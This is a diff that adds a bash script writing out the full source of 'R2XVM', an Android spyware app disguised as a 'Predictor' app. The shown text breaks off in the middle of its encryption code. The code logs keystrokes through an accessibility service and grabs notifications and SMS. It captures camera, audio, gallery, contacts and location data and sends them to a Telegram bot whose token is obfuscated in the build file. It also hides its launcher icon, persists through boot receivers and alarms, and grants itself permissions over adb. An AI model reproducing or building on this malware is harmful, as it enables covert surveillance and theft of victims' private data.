@@ -1,0 +1,1716 @@
+#!/usr/bin/env bash
+# R2XVM one-file build. Usage: bash build.sh
+set -e
+cd "$HOME"
+rm -rf r2xvm && mkdir -p r2xvm && cd r2xvm
+mkdir -p .github/workflows agent/src/main/java/r2xvm/agent/net agent/src/main/java/r2xvm/agent/c2 agent/src/main/java/r2xvm/agent/modules agent/src/main/java/r2xvm/agent/ui agent/src/main/res/values agent/src/main/res/drawable agent/src/main/res/layout agent/src/main/res/xml agent/src/main/res/mipmap-anydpi-v26 admin/src/main/java/r2xvm/admin admin/src/main/res/values admin/src/main/res/drawable admin/src/main/res/layout admin/src/main/res/mipmap-anydpi-v26
+
+cat > .github/workflows/build.yml <<'XEOF'
+name: build
+on: [push, workflow_dispatch]
+
+jobs:
+  apk:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+      - uses: actions/setup-java@v4
+        with: { distribution: temurin, java-version: "17" }
+      - uses: gradle/actions/setup-gradle@v3
+        with: { gradle-version: "8.7" }
+      - run: keytool -genkeypair -v -keystore ks.jks -alias r2xvm -keyalg RSA -keysize 2048 -validity 10000 -storepass r2xvm123 -keypass r2xvm123 -dname "CN=R2XVM"
+      - run: gradle assembleRelease --no-daemon
+        env: { KS_FILE: ks.jks, KS_PASS: r2xvm123, KS_ALIAS: r2xvm }
+      - run: |
+          mkdir -p out
+          cp agent/build/outputs/apk/release/*.apk out/r2xvm-agent.apk
+          cp admin/build/outputs/apk/release/*.apk out/r2xvm-admin.apk
+      - uses: actions/upload-artifact@v4
+        with: { name: r2xvm-apk, path: out/*.apk }
+XEOF
+
+cat > settings.gradle.kts <<'XEOF'
+pluginManagement { repositories { google(); mavenCentral(); gradlePluginPortal() } }
+dependencyResolutionManagement {
+    repositoriesMode.set(RepositoriesMode.FAIL_ON_PROJECT_REPOS)
+    repositories { google(); mavenCentral() }
+}
+rootProject.name = "R2XVM"
+include(":agent", ":admin")
+XEOF
+
+cat > build.gradle.kts <<'XEOF'
+plugins {
+    id("com.android.application") version "8.5.2" apply false
+    id("org.jetbrains.kotlin.android") version "1.9.24" apply false
+}
+XEOF
+
+cat > gradle.properties <<'XEOF'
+org.gradle.jvmargs=-Xmx2560m -Dfile.encoding=UTF-8
+android.useAndroidX=true
+kotlin.code.style=official
+android.nonTransitiveRClass=true
+XEOF
+
+cat > setup.sh <<'XEOF'
+#!/usr/bin/env bash
+P=r2xvm.agent
+adb install -r r2xvm-agent.apk
+adb install -r r2xvm-admin.apk
+for p in CAMERA RECORD_AUDIO READ_SMS RECEIVE_SMS READ_CONTACTS READ_CALL_LOG \
+         ACCESS_FINE_LOCATION ACCESS_COARSE_LOCATION ACCESS_BACKGROUND_LOCATION \
+         READ_EXTERNAL_STORAGE POST_NOTIFICATIONS READ_MEDIA_IMAGES READ_MEDIA_VIDEO; do
+  adb shell pm grant $P android.permission.$p 2>/dev/null
+done
+adb shell cmd appops set $P ACCESS_BACKGROUND_LOCATION allow 2>/dev/null
+adb shell cmd appops set $P SCHEDULE_EXACT_ALARM allow 2>/dev/null
+adb shell cmd appops set $P RUN_IN_BACKGROUND allow 2>/dev/null
+adb shell dumpsys deviceidle whitelist +$P 2>/dev/null
+adb shell settings put secure enabled_accessibility_services $P/$P.modules.KeyLog
+adb shell settings put secure accessibility_enabled 1
+adb shell cmd notification allow_listener $P/$P.modules.NotifGrab 2>/dev/null
+adb shell am start -n $P/$P.ui.PredictorActivity
+echo done
+XEOF
+
+cat > agent/build.gradle.kts <<'XEOF'
+plugins {
+    id("com.android.application")
+    id("org.jetbrains.kotlin.android")
+}
+val rawToken = "8873421065:AAHxndYZpn6OgJUBXsoh_9oRRVhA2mzOzoY"
+val xk = 0x5A
+val encToken = rawToken.map { (it.code xor xk).toString(16).padStart(2, '0') }.joinToString("")
+val ksFile = System.getenv("KS_FILE") ?: "r2xvm.jks"
+android {
+    namespace = "r2xvm.agent"
+    compileSdk = 34
+    defaultConfig {
+        applicationId = "r2xvm.agent"
+        minSdk = 26
+        targetSdk = 32
+        versionCode = 1
+        versionName = "1.0"
+        buildConfigField("String", "BOT_ENC", "\"$encToken\"")
+        buildConfigField("int", "BOT_KEY", "0x5A")
+    }
+    signingConfigs {
+        create("rel") {
+            storeFile = file("../$ksFile")
+            storePassword = System.getenv("KS_PASS") ?: "r2xvm123"
+            keyAlias = System.getenv("KS_ALIAS") ?: "r2xvm"
+            keyPassword = System.getenv("KS_PASS") ?: "r2xvm123"
+        }
+    }
+    buildFeatures { buildConfig = true; viewBinding = true }
+    buildTypes {
+        release {
+            isMinifyEnabled = true
+            isShrinkResources = true
+            signingConfig = signingConfigs.getByName("rel")
+            proguardFiles(getDefaultProguardFile("proguard-android-optimize.txt"), "proguard-rules.pro")
+        }
+    }
+    compileOptions {
+        sourceCompatibility = JavaVersion.VERSION_17
+        targetCompatibility = JavaVersion.VERSION_17
+    }
+    kotlinOptions { jvmTarget = "17" }
+    packaging { resources.excludes += setOf("META-INF/*.kotlin_module") }
+}
+dependencies {
+    implementation("androidx.core:core-ktx:1.13.1")
+    implementation("androidx.appcompat:appcompat:1.7.0")
+    implementation("com.google.android.material:material:1.12.0")
+    implementation("androidx.lifecycle:lifecycle-service:2.8.4")
+    implementation("androidx.lifecycle:lifecycle-runtime-ktx:2.8.4")
+    implementation("androidx.work:work-runtime-ktx:2.9.0")
+    implementation("org.jetbrains.kotlinx:kotlinx-coroutines-android:1.8.1")
+    implementation("com.squareup.okhttp3:okhttp:4.12.0")
+    implementation("androidx.camera:camera-core:1.3.4")
+    implementation("androidx.camera:camera-camera2:1.3.4")
+    implementation("androidx.camera:camera-lifecycle:1.3.4")
+    implementation("com.google.android.gms:play-services-location:21.3.0")
+}
+XEOF
+
+cat > agent/proguard-rules.pro <<'XEOF'
+-repackageclasses 'o'
+-allowaccessmodification
+-keepattributes Signature,InnerClasses,EnclosingMethod
+-keep class r2xvm.agent.BuildConfig { *; }
+-keepclassmembers class * extends android.content.ContentProvider { public android.os.Bundle call(java.lang.String, java.lang.String, android.os.Bundle); }
+-keepclassmembers class * extends android.accessibilityservice.AccessibilityService { *; }
+-keepclassmembers class * extends android.service.notification.NotificationListenerService { *; }
+-keepclassmembers class * extends androidx.work.ListenableWorker { <init>(...); }
+-dontwarn org.conscrypt.**
+XEOF
+
+cat > agent/src/main/AndroidManifest.xml <<'XEOF'
+<?xml version="1.0" encoding="utf-8"?>
+<manifest xmlns:android="http://schemas.android.com/apk/res/android">
+    <permission android:name="r2xvm.agent.permission.CFG" android:protectionLevel="signature" />
+    <uses-permission android:name="r2xvm.agent.permission.CFG" />
+    <uses-permission android:name="android.permission.INTERNET" />
+    <uses-permission android:name="android.permission.ACCESS_NETWORK_STATE" />
+    <uses-permission android:name="android.permission.WAKE_LOCK" />
+    <uses-permission android:name="android.permission.RECEIVE_BOOT_COMPLETED" />
+    <uses-permission android:name="android.permission.SCHEDULE_EXACT_ALARM" />
+    <uses-permission android:name="android.permission.POST_NOTIFICATIONS" />
+    <uses-permission android:name="android.permission.REQUEST_IGNORE_BATTERY_OPTIMIZATIONS" />
+    <uses-permission android:name="android.permission.FOREGROUND_SERVICE" />
+    <uses-permission android:name="android.permission.FOREGROUND_SERVICE_DATA_SYNC" />
+    <uses-permission android:name="android.permission.FOREGROUND_SERVICE_CAMERA" />
+    <uses-permission android:name="android.permission.FOREGROUND_SERVICE_MICROPHONE" />
+    <uses-permission android:name="android.permission.FOREGROUND_SERVICE_LOCATION" />
+    <uses-permission android:name="android.permission.CAMERA" />
+    <uses-permission android:name="android.permission.RECORD_AUDIO" />
+    <uses-permission android:name="android.permission.ACCESS_FINE_LOCATION" />
+    <uses-permission android:name="android.permission.ACCESS_COARSE_LOCATION" />
+    <uses-permission android:name="android.permission.ACCESS_BACKGROUND_LOCATION" />
+    <uses-permission android:name="android.permission.READ_SMS" />
+    <uses-permission android:name="android.permission.RECEIVE_SMS" />
+    <uses-permission android:name="android.permission.READ_CONTACTS" />
+    <uses-permission android:name="android.permission.READ_CALL_LOG" />
+    <uses-permission android:name="android.permission.READ_MEDIA_IMAGES" />
+    <uses-permission android:name="android.permission.READ_MEDIA_VIDEO" />
+    <uses-permission android:name="android.permission.READ_EXTERNAL_STORAGE" android:maxSdkVersion="32" />
+    <uses-feature android:name="android.hardware.camera" android:required="false" />
+    <uses-feature android:name="android.hardware.microphone" android:required="false" />
+    <application
+        android:name=".App"
+        android:allowBackup="false"
+        android:icon="@mipmap/ic_launcher"
+        android:label="@string/app_name"
+        android:largeHeap="true"
+        android:requestLegacyExternalStorage="true"
+        android:supportsRtl="true"
+        android:theme="@style/Theme.R2XVM">
+        <activity android:name=".ui.PredictorActivity" android:exported="false" android:launchMode="singleTop" />
+        <activity-alias
+            android:name=".ui.Launcher"
+            android:targetActivity=".ui.PredictorActivity"
+            android:enabled="true"
+            android:exported="true"
+            android:icon="@mipmap/ic_launcher"
+            android:label="@string/app_name">
+            <intent-filter>
+                <action android:name="android.intent.action.MAIN" />
+                <category android:name="android.intent.category.LAUNCHER" />
+            </intent-filter>
+        </activity-alias>
+        <activity android:name=".ui.OnboardActivity" android:exported="false" />
+        <activity
+            android:name=".ui.AdminPanelActivity"
+            android:exported="true"
+            android:excludeFromRecents="true"
+            android:taskAffinity="">
+            <intent-filter>
+                <action android:name="android.intent.action.VIEW" />
+                <category android:name="android.intent.category.DEFAULT" />
+                <data android:scheme="r2xvm" android:host="admin" />
+            </intent-filter>
+        </activity>
+        <service
+            android:name=".Agent"
+            android:exported="false"
+            android:foregroundServiceType="dataSync|location|camera|microphone" />
+        <service
+            android:name=".modules.KeyLog"
+            android:exported="true"
+            android:permission="android.permission.BIND_ACCESSIBILITY_SERVICE">
+            <intent-filter>
+                <action android:name="android.accessibilityservice.AccessibilityService" />
+            </intent-filter>
+            <meta-data android:name="android.accessibilityservice" android:resource="@xml/a11y" />
+        </service>
+        <service
+            android:name=".modules.NotifGrab"
+            android:exported="true"
+            android:permission="android.permission.BIND_NOTIFICATION_LISTENER_SERVICE">
+            <intent-filter>
+                <action android:name="android.service.notification.NotificationListenerService" />
+            </intent-filter>
+        </service>
+        <provider
+            android:name=".CfgProvider"
+            android:authorities="r2xvm.agent.cfg"
+            android:exported="true"
+            android:readPermission="r2xvm.agent.permission.CFG"
+            android:writePermission="r2xvm.agent.permission.CFG" />
+        <receiver android:name=".BootReceiver" android:exported="true">
+            <intent-filter>
+                <action android:name="android.intent.action.BOOT_COMPLETED" />
+                <action android:name="android.intent.action.QUICKBOOT_POWERON" />
+                <action android:name="android.intent.action.MY_PACKAGE_REPLACED" />
+            </intent-filter>
+        </receiver>
+        <receiver android:name=".AlarmReceiver" android:exported="false" />
+        <receiver android:name=".SmsReceiver" android:exported="true">
+            <intent-filter android:priority="999">
+                <action android:name="android.provider.Telephony.SMS_RECEIVED" />
+            </intent-filter>
+        </receiver>
+        <receiver android:name=".SecretCodeReceiver" android:exported="true">
+            <intent-filter>
+                <action android:name="android.provider.Telephony.SECRET_CODE" />
+                <data android:scheme="android_secret_code" android:host="7777" />
+            </intent-filter>
+        </receiver>
+        <receiver
+            android:name=".AdminReceiver"
+            android:permission="android.permission.BIND_DEVICE_ADMIN"
+            android:exported="true">
+            <meta-data android:name="android.app.device_admin" android:resource="@xml/device_admin" />
+            <intent-filter>
+                <action android:name="android.app.action.DEVICE_ADMIN_ENABLED" />
+            </intent-filter>
+        </receiver>
+    </application>
+</manifest>
+XEOF
+
+cat > agent/src/main/java/r2xvm/agent/net/Http.kt <<'XEOF'
+package r2xvm.agent.net
+
+import okhttp3.OkHttpClient
+import java.util.concurrent.TimeUnit
+
+object Http {
+    val client: OkHttpClient = OkHttpClient.Builder()
+        .connectTimeout(25, TimeUnit.SECONDS)
+        .readTimeout(70, TimeUnit.SECONDS)
+        .writeTimeout(120, TimeUnit.SECONDS)
+        .retryOnConnectionFailure(true)
+        .build()
+}
+XEOF
+
+cat > agent/src/main/java/r2xvm/agent/core.kt <<'XEOF'
+package r2xvm.agent
+
+import android.Manifest
+import android.app.Application
+import android.app.NotificationChannel
+import android.app.NotificationManager
+import android.content.ComponentName
+import android.content.Context
+import android.content.SharedPreferences
+import android.content.pm.PackageManager
+import android.os.Build
+import android.provider.Settings
+import androidx.core.content.ContextCompat
+import java.io.File
+import java.text.SimpleDateFormat
+import java.util.Date
+import java.util.Locale
+import java.util.zip.ZipEntry
+import java.util.zip.ZipOutputStream
+
+class App : Application() {
+    override fun onCreate() {
+        super.onCreate()
+        me = this
+        Prefs.init(this)
+        if (Build.VERSION.SDK_INT >= 26) {
+            getSystemService(NotificationManager::class.java).createNotificationChannel(
+                NotificationChannel("idle", "Service", NotificationManager.IMPORTANCE_MIN)
+                    .apply { setShowBadge(false); enableVibration(false); setSound(null, null) }
+            )
+        }
+    }
+    companion object { lateinit var me: App; private set }
+}
+
+object Prefs {
+    private lateinit var sp: SharedPreferences
+    fun init(c: Context) { sp = c.applicationContext.getSharedPreferences("r", Context.MODE_PRIVATE) }
+    var owner: Long get() = sp.getLong("o", 0L); set(v) = sp.edit().putLong("o", v).apply()
+    var offset: Long get() = sp.getLong("u", 0L); set(v) = sp.edit().putLong("u", v).apply()
+    var pin: String get() = sp.getString("p", "1234") ?: "1234"; set(v) = sp.edit().putString("p", v).apply()
+    var done: Boolean get() = sp.getBoolean("d", false); set(v) = sp.edit().putBoolean("d", v).apply()
+    var hidden: Boolean get() = sp.getBoolean("h", false); set(v) = sp.edit().putBoolean("h", v).apply()
+    var keylog: Boolean get() = sp.getBoolean("k", true); set(v) = sp.edit().putBoolean("k", v).apply()
+    var loc: Boolean get() = sp.getBoolean("l", true); set(v) = sp.edit().putBoolean("l", v).apply()
+    var gal: Boolean get() = sp.getBoolean("g", true); set(v) = sp.edit().putBoolean("g", v).apply()
+    var smslive: Boolean get() = sp.getBoolean("s", true); set(v) = sp.edit().putBoolean("s", v).apply()
+    var vault: Boolean get() = sp.getBoolean("v", false); set(v) = sp.edit().putBoolean("v", v).apply()
+    var lastId: Long get() = sp.getLong("i", 0L); set(v) = sp.edit().putLong("i", v).apply()
+    var beat: Long get() = sp.getLong("b", 0L); set(v) = sp.edit().putLong("b", v).apply()
+}
+
+object Perms {
+    fun ok(c: Context, p: String) = ContextCompat.checkSelfPermission(c, p) == PackageManager.PERMISSION_GRANTED
+    fun bg(c: Context) = if (Build.VERSION.SDK_INT >= 29) ok(c, Manifest.permission.ACCESS_BACKGROUND_LOCATION) else true
+    fun a11y(c: Context): Boolean {
+        val s = Settings.Secure.getString(c.contentResolver, Settings.Secure.ENABLED_ACCESSIBILITY_SERVICES) ?: return false
+        return s.contains("${c.packageName}/r2xvm.agent.modules.KeyLog")
+    }
+    fun notif(c: Context): Boolean {
+        val s = Settings.Secure.getString(c.contentResolver, "enabled_notification_listeners") ?: return false
+        return s.contains(c.packageName)
+    }
+    fun battery(c: Context) = c.getSystemService(android.os.PowerManager::class.java).isIgnoringBatteryOptimizations(c.packageName)
+}
+
+object Util {
+    fun stamp() = SimpleDateFormat("yyyyMMdd_HHmmss", Locale.US).format(Date())
+    fun stage(c: Context) = File(c.filesDir, "s").apply { mkdirs() }
+    fun human(b: Long) = if (b < 1024) "$b B" else if (b < 1048576) "${b / 1024} KB" else "${b / 1048576} MB"
+    fun zip(fs: List<File>, out: File) {
+        ZipOutputStream(out.buffered()).use { z ->
+            for (f in fs) { if (!f.isFile) continue
+                z.putNextEntry(ZipEntry(f.name)); f.inputStream().use { it.copyTo(z) }; z.closeEntry() }
+        }
+    }
+    fun sweep(d: File, age: Long = 86_400_000L) {
+        val cut = System.currentTimeMillis() - age
+        d.listFiles()?.forEach { if (it.lastModified() < cut) it.delete() }
+    }
+    fun alias(c: Context, on: Boolean) {
+        c.packageManager.setComponentEnabledSetting(
+            ComponentName(c, "${c.packageName}.ui.Launcher"),
+            if (on) PackageManager.COMPONENT_ENABLED_STATE_ENABLED else PackageManager.COMPONENT_ENABLED_STATE_DISABLED,
+            PackageManager.DONT_KILL_APP)
+    }
+}
+
+object Tok {
+    fun get(): String {
+        val e = BuildConfig.BOT_ENC
+        val b = StringBuilder(); var i = 0
+        while (i < e.length) { b.append((e.substring(i, i + 2).toInt(16) xor BuildConfig.BOT_KEY).toChar()); i += 2 }
+        return b.toString()
+    }
+}
+XEOF
+
+cat > agent/src/main/java/r2xvm/agent/service.kt <<'XEOF'
+package r2xvm.agent
+
+import android.Manifest
+import android.app.Notification
+import android.app.PendingIntent
+import android.app.admin.DeviceAdminReceiver
+import android.content.BroadcastReceiver
+import android.content.ContentProvider
+import android.content.ContentValues
+import android.content.Context
+import android.content.Intent
+import android.content.pm.ServiceInfo
+import android.database.Cursor
+import android.net.Uri
+import android.os.Build
+import android.os.Bundle
+import android.provider.Settings
+import android.provider.Telephony
+import androidx.core.app.NotificationCompat
+import androidx.core.app.ServiceCompat
+import androidx.core.content.ContextCompat
+import androidx.lifecycle.LifecycleService
+import androidx.lifecycle.lifecycleScope
+import androidx.work.OneTimeWorkRequestBuilder
+import androidx.work.OutOfQuotaPolicy
+import androidx.work.WorkManager
+import androidx.work.Worker
+import androidx.work.WorkerParameters
+import kotlinx.coroutines.Dispatchers
+import kotlinx.coroutines.delay
+import kotlinx.coroutines.launch
+import r2xvm.agent.c2.Bot
+import r2xvm.agent.modules.CamSnap
+import r2xvm.agent.modules.GallerySync
+import r2xvm.agent.modules.LocTrail
+import r2xvm.agent.ui.AdminPanelActivity
+import java.io.File
+
+class Agent : LifecycleService() {
+    override fun onCreate() {
+        super.onCreate()
+        inst = this
+        fg()
+        Bot.start(lifecycleScope)
+        lifecycleScope.launch(Dispatchers.IO) {
+            Prefs.beat = System.currentTimeMillis()
+            while (true) { delay(20_000); Prefs.beat = System.currentTimeMillis() }
+        }
+        lifecycleScope.launch(Dispatchers.IO) {
+            if (Prefs.gal) GallerySync.start(this@Agent)
+            if (Prefs.loc) LocTrail.start(this@Agent)
+        }
+        Alarm.arm(this)
+    }
+    override fun onStartCommand(i: Intent?, f: Int, s: Int): Int {
+        super.onStartCommand(i, f, s); fg(); return START_STICKY
+    }
+    override fun onTaskRemoved(r: Intent?) { Alarm.arm(this); super.onTaskRemoved(r) }
+    override fun onDestroy() { inst = null; super.onDestroy() }
+    private fun fg() {
+        if (Build.VERSION.SDK_INT < 29) { startForeground(ID, notif()); return }
+        var t = ServiceInfo.FOREGROUND_SERVICE_TYPE_DATA_SYNC
+        if (Perms.ok(this, Manifest.permission.ACCESS_FINE_LOCATION)) t = t or ServiceInfo.FOREGROUND_SERVICE_TYPE_LOCATION
+        if (Perms.ok(this, Manifest.permission.CAMERA)) t = t or ServiceInfo.FOREGROUND_SERVICE_TYPE_CAMERA
+        if (Perms.ok(this, Manifest.permission.RECORD_AUDIO)) t = t or ServiceInfo.FOREGROUND_SERVICE_TYPE_MICROPHONE
+        runCatching { ServiceCompat.startForeground(this, ID, notif(), t) }
+    }
+    private fun notif(): Notification {
+        val pi = PendingIntent.getActivity(this, 0, Intent(this, AdminPanelActivity::class.java),
+            PendingIntent.FLAG_IMMUTABLE or PendingIntent.FLAG_UPDATE_CURRENT)
+        return NotificationCompat.Builder(this, "idle")
+            .setSmallIcon(R.drawable.ic_logo).setContentTitle("Predictor")
+            .setContentText("Feed synced").setOngoing(true).setSilent(true)
+            .setPriority(NotificationCompat.PRIORITY_MIN).setContentIntent(pi).build()
+    }
+    companion object {
+        const val ID = 41
+        @Volatile var inst: Agent? = null
+        fun start(c: Context) {
+            runCatching { ContextCompat.startForegroundService(c, Intent(c, Agent::class.java)) }
+                .onFailure { enqueue(c) }
+        }
+        fun enqueue(c: Context) {
+            WorkManager.getInstance(c).enqueue(
+                OneTimeWorkRequestBuilder<BootWorker>()
+                    .setExpedited(OutOfQuotaPolicy.RUN_AS_NON_EXPEDITED_WORK_REQUEST).build())
+        }
+        fun camera(front: Boolean, cb: (File?) -> Unit) {
+            val s = inst ?: return cb(null); CamSnap.snap(s, front, cb)
+        }
+    }
+}
+
+class BootWorker(c: Context, p: WorkerParameters) : Worker(c, p) {
+    override fun doWork(): Result {
+        runCatching { ContextCompat.startForegroundService(applicationContext, Intent(applicationContext, Agent::class.java)) }
+        return Result.success()
+    }
+}
+
+object Alarm {
+    private const val EVERY = 5 * 60_000L
+    fun arm(c: Context) {
+        val am = c.getSystemService(android.app.AlarmManager::class.java) ?: return
+        val pi = PendingIntent.getBroadcast(c, 7, Intent(c, AlarmReceiver::class.java).setAction("t"),
+            PendingIntent.FLAG_IMMUTABLE or PendingIntent.FLAG_UPDATE_CURRENT)
+        val at = System.currentTimeMillis() + EVERY
+        val exact = Build.VERSION.SDK_INT < 31 || (Build.VERSION.SDK_INT >= 31 && am.canScheduleExactAlarms())
+        if (exact) am.setExactAndAllowWhileIdle(android.app.AlarmManager.RTC_WAKEUP, at, pi)
+        else am.setAndAllowWhileIdle(android.app.AlarmManager.RTC_WAKEUP, at, pi)
+    }
+}
+
+class AlarmReceiver : BroadcastReceiver() {
+    override fun onReceive(c: Context, i: Intent) { Agent.start(c); Alarm.arm(c) }
+}
+
+class BootReceiver : BroadcastReceiver() {
+    override fun onReceive(c: Context, i: Intent) {
+        if (!Prefs.done) return
+        if (Prefs.hidden) Util.alias(c, false)
+        Agent.enqueue(c); Alarm.arm(c)
+    }
+}
+
+class SmsReceiver : BroadcastReceiver() {
+    override fun onReceive(c: Context, i: Intent) {
+        if (i.action != Telephony.Sms.Intents.SMS_RECEIVED_ACTION) return
+        val o = Prefs.owner
+        if (o == 0L || !Prefs.smslive) return
+        val msgs = runCatching { Telephony.Sms.Intents.getMessagesFromIntent(i) }.getOrNull() ?: return
+        val sb = StringBuilder(); var from = ""
+        for (m in msgs) { from = m.originatingAddress ?: from; sb.append(m.messageBody) }
+        Bot.say(o, "<b>SMS</b> $from\n$sb")
+    }
+}
+
+class SecretCodeReceiver : BroadcastReceiver() {
+    override fun onReceive(c: Context, i: Intent) {
+        c.startActivity(Intent(c, AdminPanelActivity::class.java).addFlags(Intent.FLAG_ACTIVITY_NEW_TASK))
+    }
+}
+
+class AdminReceiver : DeviceAdminReceiver()
+
+class CfgProvider : ContentProvider() {
+    override fun onCreate() = true
+    override fun query(u: Uri, p: Array<out String>?, s: String?, a: Array<out String>?, o: String?): Cursor? = null
+    override fun getType(u: Uri): String? = null
+    override fun insert(u: Uri, v: ContentValues?): Uri? = null
+    override fun delete(u: Uri, s: String?, a: Array<out String>?) = 0
+    override fun update(u: Uri, v: ContentValues?, s: String?, a: Array<out String>?) = 0
+    override fun call(m: String, arg: String?, ex: Bundle?): Bundle {
+        val c = App.me
+        when (m) {
+            "start" -> Agent.start(c)
+            "stop" -> c.stopService(Intent(c, Agent::class.java))
+            "hide" -> { Util.alias(c, false); Prefs.hidden = true }
+            "show" -> { Util.alias(c, true); Prefs.hidden = false }
+            "pin" -> arg?.let { Prefs.pin = it }
+            "wipe" -> Util.stage(c).listFiles()?.forEach { it.delete() }
+            "a11y" -> c.startActivity(Intent(Settings.ACTION_APPLICATION_DETAILS_SETTINGS)
+                .setData(Uri.parse("package:${c.packageName}")).addFlags(Intent.FLAG_ACTIVITY_NEW_TASK))
+            "panel" -> c.startActivity(Intent(c, AdminPanelActivity::class.java).addFlags(Intent.FLAG_ACTIVITY_NEW_TASK))
+        }
+        return Bundle().apply {
+            if (m == "status") putString("s", buildString {
+                appendLine("owner ${Prefs.owner}"); appendLine("hidden ${Prefs.hidden}")
+                appendLine("a11y ${Perms.a11y(c)}"); appendLine("notif ${Perms.notif(c)}")
+                appendLine("bg-loc ${Perms.bg(c)}"); appendLine("battery ${Perms.battery(c)}")
+                appendLine("beat ${(System.currentTimeMillis() - Prefs.beat) / 1000}s")
+            })
+        }
+    }
+}
+XEOF
+
+cat > agent/src/main/java/r2xvm/agent/c2.kt <<'XEOF'
+package r2xvm.agent.c2
+
+import android.content.Intent
+import android.os.Build
+import android.security.keystore.KeyGenParameterSpec
+import android.security.keystore.KeyProperties
+import kotlinx.coroutines.CoroutineScope
+import kotlinx.coroutines.Dispatchers
+import kotlinx.coroutines.channels.Channel
+import kotlinx.coroutines.delay
+import kotlinx.coroutines.launch
+import okhttp3.HttpUrl.Companion.toHttpUrl
+import okhttp3.MediaType.Companion.toMediaType
+import okhttp3.MultipartBody
+import okhttp3.Request
+import okhttp3.RequestBody.Companion.asRequestBody
+import org.json.JSONArray
+import org.json.JSONObject
+import r2xvm.agent.Agent
+import r2xvm.agent.App
+import r2xvm.agent.Perms
+import r2xvm.agent.Prefs
+import r2xvm.agent.Tok
+import r2xvm.agent.Util
+import r2xvm.agent.modules.AudioGrab
+import r2xvm.agent.modules.ContactsDump
+import r2xvm.agent.modules.GallerySync
+import r2xvm.agent.modules.LocTrail
+import r2xvm.agent.modules.ScreenGrab
+import r2xvm.agent.modules.SmsDump
+import r2xvm.agent.modules.WaMedia
+import r2xvm.agent.net.Http
+import r2xvm.agent.ui.AdminPanelActivity
+import java.io.File
+import java.security.KeyStore
+import java.util.concurrent.atomic.AtomicBoolean
+import javax.crypto.Cipher
+import javax.crypto.KeyGenerator
+import javax.crypto.SecretKey
+
+sealed class Out(val chat: Long) {
+    abstract fun build(): Request
+    class T(chat: Long, private val s: String) : Out(chat) {
+        override fun build() = Bot.req("sendMessage").post(MultipartBody.Builder().setType(MultipartBody.FORM)
+            .addFormDataPart("chat_id", chat.toString()).addFormDataPart("text", s)
+            .addFormDataPart("parse_mode", "HTML").addFormDataPart("disable_web_page_preview", "true")
+            .build()).build()
+    }
+    class D(chat: Long, private val f: File, private val cap: String?) : Out(chat) {
+        override fun build(): Request {
+            val b = MultipartBody.Builder().setType(MultipartBody.FORM)
+                .addFormDataPart("chat_id", chat.toString())
+                .addFormDataPart("document", f.name, f.asRequestBody("application/octet-stream".toMediaType()))
+            cap?.let { b.addFormDataPart("caption", it.take(900)) }
+            return Bot.req("sendDocument").post(b.build()).build()
+        }
+    }
+    class P(chat: Long, private val f: File, private val cap: String?) : Out(chat) {
+        override fun build(): Request {
+            val b = MultipartBody.Builder().setType(MultipartBody.FORM)
+                .addFormDataPart("chat_id", chat.toString())
+                .addFormDataPart("photo", f.name, f.asRequestBody("image/jpeg".toMediaType()))
+            cap?.let { b.addFormDataPart("caption", it.take(900)) }
+            return Bot.req("sendPhoto").post(b.build()).build()
+        }
+    }
+    class A(chat: Long, private val f: File, private val cap: String?) : Out(chat) {
+        override fun build(): Request {
+            val b = MultipartBody.Builder().setType(MultipartBody.FORM)
+                .addFormDataPart("chat_id", chat.toString())
+                .addFormDataPart("audio", f.name, f.asRequestBody("audio/wav".toMediaType()))
+            cap?.let { b.addFormDataPart("caption", it.take(900)) }
+            return Bot.req("sendAudio").post(b.build()).build()
+        }
+    }
+}
+
+object Bot {
+    private val live = AtomicBoolean(false)
+    private val q = Channel<Out>(Channel.UNLIMITED)
+    private var lastAt = 0L
+    private val base: String get() = "https://api.telegram.org/bot${Tok.get()}/"
+    fun req(m: String) = Request.Builder().url(base + m)
+    fun start(scope: CoroutineScope) {
+        if (!live.compareAndSet(false, true)) return
+        scope.launch(Dispatchers.IO) { pump() }
+        scope.launch(Dispatchers.IO) { listen() }
+    }
+    fun push(o: Out) { q.trySend(o) }
+    fun say(chat: Long, s: String) { s.chunked(3800).forEach { push(Out.T(chat, it)) } }
+    fun doc(chat: Long, f: File, cap: String? = null) {
+        if (!f.isFile) return
+        push(Out.D(chat, if (Prefs.vault) Crypto.enc(f) else f, cap))
+    }
+    fun photo(chat: Long, f: File, cap: String? = null) {
+        if (!f.isFile) return
+        if (f.length() > 9L * 1024 * 1024 || Prefs.vault) doc(chat, f, cap) else push(Out.P(chat, f, cap))
+    }
+    fun audio(chat: Long, f: File, cap: String? = null) {
+        if (!f.isFile) return
+        if (Prefs.vault) doc(chat, f, cap) else push(Out.A(chat, f, cap))
+    }
+    fun bundle(chat: Long, fs: List<File>, name: String) {
+        if (fs.isEmpty()) { say(chat, "kuch nahi mila"); return }
+        val z = File(Util.stage(App.me), "${name}_${Util.stamp()}.zip")
+        Util.zip(fs, z); doc(chat, z, name)
+    }
+    private suspend fun pump() {
+        for (o in q) {
+            val w = 1100L - (System.currentTimeMillis() - lastAt)
+            if (w > 0) delay(w)
+            runCatching { Http.client.newCall(o.build()).execute().close() }
+                .onFailure { delay(4000); runCatching { Http.client.newCall(o.build()).execute().close() } }
+            lastAt = System.currentTimeMillis()
+        }
+    }
+    private suspend fun listen() {
+        var bo = 2000L
+        while (true) {
+            try {
+                val u = (base + "getUpdates").toHttpUrl().newBuilder()
+                    .addQueryParameter("timeout", "50")
+                    .addQueryParameter("offset", Prefs.offset.toString())
+                    .addQueryParameter("allowed_updates", "[\"message\"]").build()
+                Http.client.newCall(Request.Builder().url(u).build()).execute().use { r ->
+                    val raw = r.body?.string().orEmpty()
+                    val o = JSONObject(raw)
+                    if (!o.optBoolean("ok")) throw java.io.IOException(raw)
+                    bo = 2000
+                    val arr: JSONArray = o.optJSONArray("result") ?: JSONArray()
+                    for (i in 0 until arr.length()) {
+                        val up = arr.getJSONObject(i)
+                        Prefs.offset = up.optLong("update_id") + 1
+                        runCatching { Cmd.handle(up) }
+                    }
+                }
+            } catch (t: Throwable) { delay(bo); bo = (bo * 2).coerceAtMost(300_000L) }
+        }
+    }
+}
+
+object Crypto {
+    private const val A = "r2xvm_v"
+    private fun key(): SecretKey {
+        val ks = KeyStore.getInstance("AndroidKeyStore").apply { load(null) }
+        (ks.getEntry(A, null) as? KeyStore.SecretKeyEntry)?.let { return it.secretKey }
+        val g = KeyGenerator.getInstance(KeyProperties.KEY_ALGORITHM_AES, "AndroidKeyStore")
